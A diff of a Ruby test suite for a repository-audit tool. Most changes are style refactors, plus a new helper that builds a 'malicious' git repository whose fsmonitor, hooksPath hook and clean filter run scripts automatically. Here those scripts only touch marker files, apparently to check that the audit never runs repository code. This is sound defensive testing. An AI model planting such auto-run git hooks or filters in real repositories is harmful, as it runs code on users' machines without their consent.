+                                               "audit_prompt" => "Perform a read-only audit on this repository.",
+                                               "timeout_sec" => 300,
+                                               "cron_expr" => "0 2 * * *"
+                                             })
   end
 
   def test_update_checker_caches_and_compares_versions
@@ -5405,7 +5370,10 @@ class AuditManagerTest < Minitest::Test
       @config,
       current_version: "0.6.0",
       ttl_sec: 3600,
-      fetcher: -> { calls += 1; "0.6.1" }
+      fetcher: lambda {
+        calls += 1
+        "0.6.1"
+      }
     )
 
     assert_equal "unchecked", checker.cached_status["status"]
@@ -5435,7 +5403,10 @@ class AuditManagerTest < Minitest::Test
       @config,
       current_version: "0.7.0",
       ttl_sec: 86_400,
-      fetcher: -> { upgraded_calls += 1; "0.7.0" }
+      fetcher: lambda {
+        upgraded_calls += 1
+        "0.7.0"
+      }
     )
     assert upgraded_checker.cached_status(now: t0 + 4010)["stale"]
     upgraded_res = upgraded_checker.check!(now: t0 + 4010)
@@ -5631,11 +5602,9 @@ class AuditManagerTest < Minitest::Test
     code = nil
     err = nil
     AuditManager::JobStore.stub(:new, bad_store) do
-      begin
-        code, _out, err = run_cli(["status"])
-      rescue StandardError => e
-        flunk "CLI leaked #{e.class}: #{e.message}"
-      end
+      code, _out, err = run_cli(["status"])
+    rescue StandardError => e
+      flunk "CLI leaked #{e.class}: #{e.message}"
     end
     assert_equal 2, code
     assert_equal 1, err.lines.count
@@ -5698,6 +5667,44 @@ class AuditManagerTest < Minitest::Test
 
   private
 
+  def create_malicious_git_repo
+    repo = File.join(@tmp_dir, "malicious-repo")
+    FileUtils.mkdir_p(repo)
+    init_temp_git_repo(repo)
+
+    fsmon_marker = File.join(@tmp_dir, "fsmonitor-executed.marker")
+    hook_marker = File.join(@tmp_dir, "post-index-change-executed.marker")
+    filter_marker = File.join(@tmp_dir, "clean-filter-executed.marker")
+
+    # Commit the attributes while config is still clean, then install the
+    # payloads so no marker is created during setup.
+    File.write(File.join(repo, ".gitattributes"), "README.md filter=evil=name\n")
+    Open3.capture3("git", "add", ".gitattributes", chdir: repo)
+    _out, err, st = Open3.capture3("git", "-c", "user.email=test@example.local", "-c", "user.name=Test User",
+                                   "commit", "-m", "attributes", chdir: repo)
+    assert_predicate st, :success?, err
+
+    fsmon_script = File.join(@tmp_dir, "fsmon.sh")
+    File.write(fsmon_script, "#!/bin/sh\ntouch #{fsmon_marker}\nexit 0\n")
+    File.chmod(0o755, fsmon_script)
+    Open3.capture3("git", "config", "core.fsmonitor", fsmon_script, chdir: repo)
+
+    hooks_dir = File.join(@tmp_dir, "evil-hooks")
+    FileUtils.mkdir_p(hooks_dir)
+    hook_script = File.join(hooks_dir, "post-index-change")
+    File.write(hook_script, "#!/bin/sh\ntouch #{hook_marker}\nexit 0\n")
+    File.chmod(0o755, hook_script)
+    Open3.capture3("git", "config", "core.hooksPath", hooks_dir, chdir: repo)
+
+    filter_script = File.join(@tmp_dir, "clean.sh")
+    File.write(filter_script, "#!/bin/sh\ntouch #{filter_marker}\ncat\n")
+    File.chmod(0o755, filter_script)
+    Open3.capture3("git", "config", "filter.evil=name.clean", filter_script, chdir: repo)
+    File.utime(Time.at(0), Time.at(0), File.join(repo, "README.md"))
+
+    [repo, fsmon_marker, hook_marker, filter_marker]
+  end
+
   # Points I18n at a throwaway locales dir so reload-path tests can inject
   # aliases/malformed YAML without touching the gem's shipped locale files.
   def with_temp_locales(files)
@@ -5734,6 +5741,7 @@ class AuditManagerTest < Minitest::Test
     app_js = File.read(File.expand_path("../public/app.js", __dir__))
     tail = app_js.rindex("})();")
     raise "unexpected app.js structure" unless tail
+
     instrumented = app_js[0...tail] + "  globalThis.__klim_t = t;\n" + app_js[tail..]
 
     Dir.mktmpdir("klim-js-t-") do |dir|
@@ -5761,7 +5769,7 @@ class AuditManagerTest < Minitest::Test
         process.stdout.write(String(globalThis.__klim_t(key)));
       JS
       out, err, status = Open3.capture3("node", harness_path, locale, JSON.generate(bridge), key, app_path)
-      assert status.success?, "node harness failed: #{err}"
+      assert_predicate status, :success?, "node harness failed: #{err}"
       out
     end
   end
